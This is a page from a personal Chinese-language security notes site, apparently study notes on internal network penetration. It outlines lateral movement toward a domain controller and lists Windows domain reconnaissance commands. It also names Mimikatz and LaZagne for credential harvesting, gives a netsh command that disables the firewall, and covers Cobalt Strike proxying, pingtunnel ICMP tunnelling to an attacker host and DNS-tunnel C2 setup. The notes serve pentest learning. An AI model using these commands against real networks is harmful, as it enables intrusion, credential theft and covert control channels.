@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="zh" dir="ltr"><head><title>内网渗透 · MAKA</title><meta charset="utf-8"/><link rel="preload" href="../../index-3c8482d9.css" as="style"/><link rel="preload" href="../../prescript-5f9730b1.js" as="script"/><link rel="preload" href="../../static/icons-405a33f1.svg" as="image" type="image/svg+xml" data-icon-sprite/><meta name="viewport" content="width=device-width, initial-scale=1.0"/><meta property="og:site_name" content="MAKA 的笔记"/><meta property="og:title" content="内网渗透 · MAKA"/><meta property="og:type" content="website"/><meta name="twitter:card" content="summary_large_image"/><meta name="twitter:title" content="内网渗透 · MAKA"/><meta name="twitter:description" content="内网渗透 内网渗透（Internal Network Penetration）是指在获得目标网络内部某台主机的访问权限后，以该主机为跳板，进一步探测、攻击和控制在同一内部网络中的其他设备与资源的过程。这是渗透测试和红队行动的关键阶段，旨在模拟真实攻击者的横向移动能力。 工作流程 假设攻击者已经通过Web漏洞获得了一个Web服务器的www-data权限。 初始立足：在Web服务器上传一个Web Shell或反向Shell。 建立通道：通过Web Shell上传一个HTTP隧道代理客户端（如reGeorg的tunnel.jsp），并在本地启动对应服务端。此时，攻击者的攻击机可以通过本地的一个端口（..."/><meta property="og:description" content="内网渗透 内网渗透（Internal Network Penetration）是指在获得目标网络内部某台主机的访问权限后，以该主机为跳板，进一步探测、攻击和控制在同一内部网络中的其他设备与资源的过程。这是渗透测试和红队行动的关键阶段，旨在模拟真实攻击者的横向移动能力。 工作流程 假设攻击者已经通过Web漏洞获得了一个Web服务器的www-data权限。 初始立足：在Web服务器上传一个Web Shell或反向Shell。 建立通道：通过Web Shell上传一个HTTP隧道代理客户端（如reGeorg的tunnel.jsp），并在本地启动对应服务端。此时，攻击者的攻击机可以通过本地的一个端口（..."/><meta property="og:image:alt" content="内网渗透 内网渗透（Internal Network Penetration）是指在获得目标网络内部某台主机的访问权限后，以该主机为跳板，进一步探测、攻击和控制在同一内部网络中的其他设备与资源的过程。这是渗透测试和红队行动的关键阶段，旨在模拟真实攻击者的横向移动能力。 工作流程 假设攻击者已经通过Web漏洞获得了一个Web服务器的www-data权限。 初始立足：在Web服务器上传一个Web Shell或反向Shell。 建立通道：通过Web Shell上传一个HTTP隧道代理客户端（如reGeorg的tunnel.jsp），并在本地启动对应服务端。此时，攻击者的攻击机可以通过本地的一个端口（..."/><meta property="og:image" content="https://maka-baka-666.github.io/maka-notes/static/og-image.png"/><meta property="og:image:url" content="https://maka-baka-666.github.io/maka-notes/static/og-image.png"/><meta name="twitter:image" content="https://maka-baka-666.github.io/maka-notes/static/og-image.png"/><meta property="og:image:type" content="image/.png"/><meta property="twitter:domain" content="maka-baka-666.github.io/maka-notes"/><meta property="og:url" content="https://maka-baka-666.github.io/maka-notes/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/"/><meta property="twitter:url" content="https://maka-baka-666.github.io/maka-notes/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/"/><link rel="canonical" href="https://maka-baka-666.github.io/maka-notes/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/"/><link rel="icon" href="../../static/icon.png"/><meta name="description" content="内网渗透 内网渗透（Internal Network Penetration）是指在获得目标网络内部某台主机的访问权限后，以该主机为跳板，进一步探测、攻击和控制在同一内部网络中的其他设备与资源的过程。这是渗透测试和红队行动的关键阶段，旨在模拟真实攻击者的横向移动能力。 工作流程 假设攻击者已经通过Web漏洞获得了一个Web服务器的www-data权限。 初始立足：在Web服务器上传一个Web Shell或反向Shell。 建立通道：通过Web Shell上传一个HTTP隧道代理客户端（如reGeorg的tunnel.jsp），并在本地启动对应服务端。此时，攻击者的攻击机可以通过本地的一个端口（..."/><meta name="generator" content="Quartz"/><link href="../../index-3c8482d9.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../component-110a2025.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-d890f4bb.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-12ad65a1.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-cc3b757c.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-1f3a175f.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-e231eb6c.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-f58522a5.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-615be283.css" rel="stylesheet" type="text/css" data-persist="true"/><link href="../../static/resource-style-59e3b7a2.css" rel="stylesheet" type="text/css" data-persist="true"/><script src="../../prescript-5f9730b1.js" type="application/javascript" data-persist="true"></script><script type="application/javascript" data-persist="true">const fetchData = fetch("../../static/contentIndex.json").then(r => { if (!r.ok) throw new Error("HTTP " + r.status); return r.json() }).catch(e => { console.warn("[Quartz] Could not load ../../static/contentIndex.json (" + e.message + "); is configuration.contentIndex disabled?"); return {} });window.quartzStaticUrl = new URL("../../static/", location.href).href</script></head><body data-slug="网络安全/内网渗透/index" data-basepath="/maka-notes"><div id="quartz-root" class="page" data-frame="default"><div id="quartz-body"><aside class="left sidebar" data-sidebar-mode="fit"><h2 class="page-title" data-quartz-plugin="page-title" data-quartz-component="PageTitle"><a href="../..">MAKA 的笔记</a></h2><div class="mobile-only"><div class="spacer" data-quartz-plugin="spacer" data-quartz-component="Spacer"></div></div><div class="flex-component" style="flex-direction: row; flex-wrap: nowrap; gap: 0.5rem;"><div style="flex-grow: 1; flex-shrink: 1; flex-basis: auto; order: 0; align-self: center; justify-self: center;"><div class="search" data-quartz-plugin="search" data-quartz-component="Search"><button class="search-button" aria-label="搜索" aria-expanded="false"><svg role="img" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 19.9 19.7"><title>Search</title><g class="search-path" fill="none"><path stroke-linecap="square" d="M18.5 18.3l-5.4-5.4"></path><circle cx="8" cy="8" r="7"></circle></g></svg><p>搜索</p></button><div class="search-container mod-dim"><div class="search-space" data-preview="true"><div class="search-preview popover hover-popover"></div><div class="search-prompt prompt"><input autocomplete="off" class="search-bar prompt-input" name="search" type="text" aria-label="搜索内容..." placeholder="搜索内容..."/><div class="search-layout" data-preview="true" data-field-priority="[&quot;title&quot;,&quot;content&quot;,&quot;tags&quot;]"></div></div></div></div></div></div><div style="flex-grow: 0; flex-shrink: 1; flex-basis: auto; order: 0; align-self: center; justify-self: center;"><button class="darkmode" aria-label="暗色模式" data-quartz-plugin="darkmode" data-quartz-component="Darkmode"><svg data-icon="darkmode-day" xmlns="http://www.w3.org/2000/svg" class="dayIcon" viewBox="0 0 35 35" aria-label="暗色模式"><title>暗色模式</title><use href="../../static/icons-405a33f1.svg#darkmode-day"></use></svg><svg data-icon="darkmode-night" xmlns="http://www.w3.org/2000/svg" class="nightIcon" viewBox="0 0 100 100" aria-label="亮色模式"><title>亮色模式</title><use href="../../static/icons-405a33f1.svg#darkmode-night"></use></svg></button></div></div><div class="explorer" data-behavior="link" data-collapsed="collapsed" data-savestate="true" data-data-fns="{&quot;order&quot;:[&quot;filter&quot;,&quot;map&quot;,&quot;sort&quot;],&quot;sort&quot;:[{&quot;by&quot;:&quot;folder&quot;},{&quot;by&quot;:&quot;title&quot;}],&quot;filterFn&quot;:&quot;(node) => node.slugSegment !== \&quot;tags\&quot;&quot;,&quot;mapFn&quot;:&quot;(node) => {\n    return node;\n  }&quot;}" data-quartz-plugin="explorer" data-quartz-component="Explorer"><button type="button" class="explorer-toggle mobile-explorer hide-until-loaded" data-mobile="true" aria-controls="explorer-131" aria-label="探索"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide-menu"><line x1="4" x2="20" y1="12" y2="12"></line><line x1="4" x2="20" y1="6" y2="6"></line><line x1="4" x2="20" y1="18" y2="18"></line></svg></button><button type="button" class="title-button explorer-toggle desktop-explorer" data-mobile="false" aria-expanded="true"><h2>探索</h2><svg xmlns="http://www.w3.org/2000/svg" width="14" height="14" viewBox="5 8 14 8" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="fold"><polyline points="6 9 12 15 18 9"></polyline></svg></button><div id="explorer-131" class="explorer-content" role="group"><ul class="explorer-ul nav-files-container overflow" id="explorer-list-0"><li class="overflow-end"></li></ul></div><template class="template-file"><li class="tree-item nav-file"><a href="#" class="nav-file-title tree-item-self tappable is-clickable"><span class="tree-item-inner nav-file-title-content"></span></a></li></template><template class="template-folder"><li class="tree-item nav-folder"><div class="folder-container nav-folder-title tree-item-self is-clickable mod-collapsible"><div class="folder-icon tree-item-icon collapse-icon"><svg xmlns="http://www.w3.org/2000/svg" width="12" height="12" viewBox="5 8 14 8" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><polyline points="6 9 12 15 18 9"></polyline></svg></div><div><button class="folder-button"><span class="folder-title tree-item-inner nav-folder-title-content"></span></button></div></div><div class="folder-outer"><ul class="content tree-item-children nav-folder-children"><li class="tree-item-spacer" aria-hidden="true"></li></ul></div></li></template></div></aside><main class="center"><div class="page-header"><div class="popover-hint"><nav class="breadcrumb-container" aria-label="breadcrumbs" data-quartz-plugin="breadcrumbs" data-quartz-component="Breadcrumbs"><div class="breadcrumb-element"><a href="../../">Home</a><p> ❯ </p></div><div class="breadcrumb-element"><a href="../../网络安全/">网络安全</a><p> ❯ </p></div><div class="breadcrumb-element"><a href>内网渗透</a></div></nav><h1 class="article-title inline-title" data-quartz-plugin="article-title" data-quartz-component="ArticleTitle">内网渗透</h1></div></div><div class="popover-hint" data-quartz-plugin="folder-page" data-quartz-component="FolderPage"><article class><div class="markdown-preview-view markdown-rendered"><div class="el-h1"><h1 id="内网渗透" data-heading="内网渗透"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>内网渗透<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#内网渗透" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h1></div>
+<div class="el-p"><p>内网渗透（Internal Network<br/>
+Penetration）是指在获得目标网络内部某台主机的访问权限后，以该主机为跳板，进一步探测、攻击和控制在<strong>同一内部网络</strong>中的其他设备与资源的过程。这是渗透测试和红队行动的关键阶段，旨在模拟真实攻击者的横向移动能力。</p></div>
+<div class="el-h3"><h3 id="工作流程" data-heading="工作流程"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>工作流程<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#工作流程" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-p"><p>假设攻击者已经通过Web漏洞获得了一个Web服务器的www-data权限。</p></div>
+<div class="el-ol"><ol>
+<li>
+<p><strong>初始立足</strong>：在Web服务器上传一个Web Shell或反向Shell。</p>
+</li>
+<li>
+<p><strong>建立通道</strong>：通过Web<br/>
+Shell上传一个HTTP隧道代理客户端（如reGeorg的tunnel.jsp），并在本地启动对应服务端。此时，攻击者的攻击机可以通过本地的一个端口（如1080）发送流量，流量会通过Web服务器的80/443端口被转发到内网。</p>
+</li>
+<li>
+<p><strong>信息收集</strong>：配置Proxychains（Linux）或Proxifier（Windows）让所有工具流量走127.0.0.1:1080。然后使用nmap扫描内网网段，发现存活主机。</p>
+</li>
+<li>
+<p><strong>权限提升</strong>：在Web服务器上尝试本地提权，获得管理员密码或Hash。</p>
+</li>
+<li><span class="list-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>
+<p><strong>横向移动</strong>：</p>
+<ul class="has-list-bullet">
+<li><span class="list-bullet"></span>
+<p>通过代理，使用收集到的密码，尝试用psexec.py（来自Impacket）登录同一网段的其他机器。</p>
+</li>
+<li><span class="list-bullet"></span>
+<p>在新控制的机器上运行Mimikatz（通过代理传输），抓取更多域用户凭据。</p>
+</li>
+<li><span class="list-bullet"></span>
+<p>通过代理，使用BloodHound收集器SharpHound.exe收集整个域的拓扑关系。</p>
+</li>
+</ul>
+</li>
+<li>
+<p><strong>攻击域控</strong>：分析BloodHound数据，发现攻击路径。例如，发现Web服务器所在的机器账号有到某台服务器的权限，那台服务器的某个用户又在“域管理员组”中。沿着这条路径，通过多级代理，最终攻击域控制器。</p>
+</li>
+<li>
+<p><strong>持久化</strong>：在关键机器上安装更稳定的后门或代理服务。</p>
+</li>
+</ol></div>
+<div class="el-h3"><h3 id="域环境" data-heading="域环境"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>域环境<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#域环境" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-p"><p>单域</p></div>
+<div class="el-p"><p>一个独立、自包含的管理单位。就像<strong>一家独立的公司</strong>。</p></div>
+<div class="el-p"><p>父子域</p></div>
+<div class="el-p"><p>在现有域（父域）下创建一个新的子域，形成<strong>层级关系</strong>。就像集团公司下的<strong>子公司</strong>。</p></div>
+<div class="el-p"><p>域树</p></div>
+<div class="el-p"><p><strong>一个或多个通过父子关系连接起来的域的集合</strong>。就像整个<strong>集团公司及其所有子公司</strong>的完整家族</p></div>
+<div class="el-p"><p>域森林</p></div>
+<div class="el-p"><p><strong>一棵或多棵域树的集合</strong>。就像<strong>一个由多个不同品牌的集团组成的联合体或联盟</strong>。</p></div>
+<div class="el-h3"><h3 id="信息收集命令" data-heading="信息收集命令"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>信息收集命令<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#信息收集命令" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-p"><p>基本信息手机操作演示</p></div>
+<div class="el-p"><p>旨在了解服务器的计算机基本信息，为后续判断服务器角色，网络环境等做准备</p></div>
+<div class="el-p"><p>Systeminfo详细信息</p></div>
+<div class="el-p"><p>Net start启动服务</p></div>
+<div class="el-p"><p>Tasklist进程列表</p></div>
+<div class="el-p"><p>Schtasks计划任务</p></div>
+<div class="el-p"><p>网络信息收集操作演示</p></div>
+<div class="el-p"><p>旨在了解当前服务器的网络接口信息，为判断当绝角色，功能，网络架构做准备</p></div>
+<div class="el-p"><p>Ipconfig /all 判断存在域 Windows IP 配置 里的 主DNS后缀 是否有后缀</p></div>
+<div class="el-p"><p>有则是域环境，没有则是工作组</p></div>
+<div class="el-p"><p>net view /domain 获取有几个域，从而判断是否是单域</p></div>
+<div class="el-p"><p>net time/domain获取域控名字</p></div>
+<div class="el-p"><p>nslookup 域控名字 获取域控ip</p></div>
+<div class="el-p"><p>netstat -ano当前网络端口开放</p></div>
+<div class="el-p"><p>系统默认常见用户身份</p></div>
+<div class="el-p"><p>Domain Admins:域管理员(默认对控制器有完全控制权)</p></div>
+<div class="el-p"><p>Domain Computers:域内机器</p></div>
+<div class="el-p"><p>Domain Controllers:域控制器</p></div>
+<div class="el-p"><p>Domain Guest:域访客，权限第</p></div>
+<div class="el-p"><p>Domain Users:域用户</p></div>
+<div class="el-p"><p>Enterprise Admins:企业系统管理员用户（默认对控制器有完全控制权）</p></div>
+<div class="el-p"><p>相关用户收集操作命令</p></div>
+<div class="el-p"><p>收集用户名方便后续进行密码爆破</p></div>
+<div class="el-p"><p>Net user 本地用户</p></div>
+<div class="el-p"><p>Net user /doamin获取域用户信息</p></div>
+<div class="el-p"><p>Wmic useraccount get /all 涉及域用户详细信息</p></div>
+<div class="el-p"><p>Net group “Domain Admins” /domain 查询域管理员账户</p></div>
+<div class="el-p"><p>Net group “Enterprise Admins” /domain 查询管理员用户组</p></div>
+<div class="el-p"><p>Net group “Domain Controllers” /domain 查询域控制器</p></div>
+<div class="el-p"><p>凭据信息收集</p></div>
+<div class="el-p"><p>收集各种密文，明文，口令等，为后续横向渗透做准备</p></div>
+<div class="el-p"><p>用户密码收集工具mimikatz 需要获取管理员权限</p></div>
+<div class="el-p"><p>各种密码收集工具xenarmor收费软件 Lazagne免费</p></div>
+<div class="el-p"><p>探测主机域控架构服务操作演示</p></div>
+<div class="el-p"><p>为后续横向思路做准备，针对应用，协议等各类攻击手法</p></div>
+<div class="el-p"><p>收集存活主机命令，ip需更改</p></div>
+<div class="el-p"><p>for /L %I in (1,1,254) Do @ping -w 1 -n 1 192.168.100.%I | findstr<br/>
+”TTL=“</p></div>
+<div class="el-h3"><h3 id="代理隧道" data-heading="代理隧道"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>代理隧道<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#代理隧道" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h3></div>
+<div class="el-p"><p>内网穿透是内网渗透的重要组成部分，主要解决内网主机无法直接与外部通信的问题。它分为<strong>代理</strong>和<strong>隧道</strong>两大类。</p></div>
+<div class="el-h4"><h4 id="代理" data-heading="代理"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>代理<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#代理" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>作为客户端和目标服务器之间的<strong>中介</strong></p></div>
+<div class="el-h5"><h5 id="cobaltstrike_44cs--proxifier" data-heading="cobaltstrike_4.4(cs) &amp; Proxifier"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>cobaltstrike_4.4(cs) &amp; Proxifier<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#cobaltstrike_44cs--proxifier" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>cs分为客户端和服务端</p></div>
+<div class="el-p"><p>服务端需在linux上运行./teamserver kali的ip 客户端连接密码</p></div>
+<div class="el-p"><p>客户端启动cobaltstrike设置主机和密码即可进入</p></div>
+<div class="el-p"><p>将cs配置好监听器，将设置好的载荷发送给受害者，运行，目标上线后，右键选择代理转发的socket4代理，写上任意端口，之后会返回设置的端口</p></div>
+<div class="el-p"><p>后启动内网渗透的代理工具Proxifier,选择配置文件里的代理服务器，点击编辑写上kali的ip地址和cs返回的端口,就可以与它进行连接了</p></div>
+<div class="el-p"><p>后续横向移动时用cs创建bind监听器后生成pyloud，在目标机器上运行,它会开启一个端口，cs连接这个端口即可让它上线,命令connect<br/>
+ip地址 端口.</p></div>
+<div class="el-h5"><h5 id="双向防火墙如何解决" data-heading="双向防火墙如何解决"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>双向防火墙如何解决<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#双向防火墙如何解决" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>这种时候sql服务器正反向连接都不行了，有三种方法</p></div>
+<div class="el-ol"><ol>
+<li>
+<p>命令关闭防火墙（需要web服务器的管理员，且在工作组中）netsh<br/>
+advfirewall set allprofiles state off</p>
+</li>
+<li>
+<p>smb协议通讯上线（默认放行）</p>
+</li>
+<li>
+<p>利用隧道技术上线（规则决定）</p>
+</li>
+</ol></div>
+<div class="el-h4"><h4 id="隧道" data-heading="隧道"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>隧道<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#隧道" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h4></div>
+<div class="el-p"><p>将一种网络协议<strong>封装在另一种协议中传输</strong></p></div>
+<div class="el-h5"><h5 id="判断出网协议" data-heading="判断出网协议"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>判断出网协议<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#判断出网协议" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>协议 判断命令</p></div>
+<div class="el-p"><p>ICMP ping ip or domain</p></div>
+<div class="el-p"><p>HTTP curl ip or domain</p></div>
+<div class="el-p"><p>SSH shh ip or domain</p></div>
+<div class="el-p"><p>DNS nslookup domain</p></div>
+<div class="el-p"><p>TCP telnet ip port</p></div>
+<div class="el-h5"><h5 id="icmp隧道cs-pingtunnel" data-heading="icmp隧道(cs&amp; pingtunnel)"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>icmp隧道(cs&amp; pingtunnel)<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#icmp隧道cs-pingtunnel" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>应用场景在目标防火墙出网设置中的icmp协议开启可用, 然后反向代理让机器上线</p></div>
+<div class="el-p"><p>需要将他发送到kali服务器和目标服务器上</p></div>
+<div class="el-p"><p>kali服务端执行代码./pingtunnel -type server</p></div>
+<div class="el-p"><p>在目标服务器上执行pingtunnel -type client -l :6666 -s kali服务端ip -t<br/>
+kali服务端ip:7777 -tcp 1 -noprint 1 -nolog 1</p></div>
+<div class="el-p"><p>cs</p></div>
+<div class="el-p"><p>127.0.0.1(反向后门生成)6666</p></div>
+<div class="el-p"><p>kali的ip地址 7777（监听上线）</p></div>
+<div class="el-h5"><h5 id="dns隧道cs服务器" data-heading="dns隧道（cs&amp;服务器）"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>dns隧道（cs&amp;服务器）<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#dns隧道cs服务器" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h5></div>
+<div class="el-p"><p>当目标内网主机只能访问特定DNS服务器，禁止了所有直接的TCP/UDP出站连接（如HTTP、HTTPS、ICMP等）时，如何建立一个隐蔽的命令与控制（C2）通道。</p></div>
+<div class="el-p"><p>前提准备</p></div>
+<div class="el-p"><p>域名，公网</p></div>
+<div class="el-p"><p>在服务器上创建dns记录</p></div>
+<div class="el-p"><p>ns2.maka.com ->c2.maka.com</p></div>
+<div class="el-p"><p>ns1.maka.com ->c2.maka.com</p></div>
+<div class="el-p"><p>c2.maka.com ->公网ip地址</p></div>
+<div class="el-p"><p>然后再cs中添加监听器</p></div>
+<div class="el-p"><p>ns2.maka.com和ns2.maka.com添加到DNS Host</p></div>
+<div class="el-p"><p>c2.maka.com添加到下面的DNS Host (Stager)</p></div>
